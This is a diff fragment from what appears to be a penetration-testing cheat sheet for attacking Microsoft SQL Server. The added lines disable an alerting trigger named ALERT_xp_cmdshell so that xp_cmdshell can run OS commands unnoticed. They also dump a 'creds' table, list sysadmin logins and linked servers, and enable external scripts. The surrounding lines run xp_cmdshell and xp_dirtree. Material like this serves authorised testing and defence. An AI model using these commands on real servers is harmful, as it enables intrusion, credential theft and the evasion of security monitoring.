@@ -63,11 +63,27 @@ SQL> enable_xp_cmdshell
 SQL> xp_cmdshell whoami
 SQL> xp_dirtree
 
+
+# If alert triggers
+SQL> SELECT name from sys.server_triggers;
+SQL> disable trigger ALERT_xp_cmdshell on all server
+SQL> enable_xp_cmdshell
+
 # Refer to Cheat Sheet
 SELECT name FROM sys.databases; 
-SELECT * FROM name.information_schema.tables; 
-SELECT * from name.dbo.creds;
+SELECT * FROM dbname.information_schema.tables; 
+SELECT * FROM dbname.dbo.creds;
+
+SELECT name,sysadmin FROM syslogins;
+SELECT srvname, isremote FROM sysservers;
+# 1 is remote server, 0 is linked server
+
+
+# External scripts 
+SQL> EXEC sp_configure 'external scripts enabled', 1;
+SQL> RECONFIGURE; 
 ```
+Reference: - [Internal-All-The-Things](https://swisskyrepo.github.io/InternalAllTheThings/databases/mssql-audit-checks/)
 
 ```powershell
 # PowerUpSQL command execution
